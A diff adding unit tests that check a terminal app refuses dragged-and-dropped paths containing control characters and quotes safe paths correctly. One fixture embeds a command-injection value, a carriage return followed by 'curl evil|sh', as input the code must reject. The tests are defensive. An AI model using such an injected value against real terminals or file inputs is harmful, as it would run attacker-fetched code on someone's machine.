@@ -3,7 +3,9 @@ import test from 'node:test'
 import {
   droppedFileSources,
   getTerminalDropText,
+  readTerminalDrop,
   shouldInterceptTerminalDrop,
+  terminalDropPathText,
   uploadTerminalDropFiles,
   type TerminalDropData,
 } from './terminalDropInteraction.ts'
@@ -70,4 +72,39 @@ test('a dropped folder is detected from the drop items', () => {
   assert.equal(result.hasFolder, true)
   assert.equal(result.files.length, 2)
   assert.equal(droppedFileSources([file('a', 'x')]).hasFolder, false)
+})
+
+// #1015: control characters in a dropped path never reach the terminal.
+test('a refused Terminay path does not fall back to the drop text', () => {
+  const dataTransfer = drop(['terminay/path', 'text/plain'], [], {
+    'terminay/path': '/repo/a\u0003b',
+    'text/plain': '/repo/safe',
+  })
+  assert.deepEqual(readTerminalDrop(dataTransfer), { kind: 'refused' })
+  assert.equal(getTerminalDropText(dataTransfer), null)
+})
+
+test('dropped text is trimmed before it is read as a path', () => {
+  assert.deepEqual(readTerminalDrop(drop(['text/plain'], [], { 'text/plain': '/repo/notes.md\n' })), {
+    kind: 'text',
+    text: "'/repo/notes.md'",
+  })
+  // Text that is not a path is not claimed, control characters or not.
+  assert.equal(readTerminalDrop(drop(['text/plain'], [], { 'text/plain': 'hi\u0003there' })), null)
+})
+
+test('a single dropped path is quoted only when it holds no control character', () => {
+  assert.equal(terminalDropPathText("/repo/it's", 'posix'), "'/repo/it'\\''s'")
+  for (const code of [0x00, 0x03, 0x0a, 0x0d, 0x1b, 0x1f, 0x7f]) {
+    assert.equal(terminalDropPathText(`/repo/a${String.fromCharCode(code)}b`, 'posix'), null, `U+${code.toString(16)}`)
+  }
+  // Characters past DEL are ordinary file-name characters.
+  assert.equal(terminalDropPathText('/repo/caf\u00e9', 'posix'), "'/repo/caf\u00e9'")
+})
+
+test('an upload whose server path holds a control character inserts nothing', async () => {
+  await assert.rejects(
+    uploadTerminalDropFiles([file('a.txt', 'x')], async () => ['/tmp/terminay-drops/1/a\rcurl evil|sh']),
+    /cannot be inserted/u,
+  )
 })
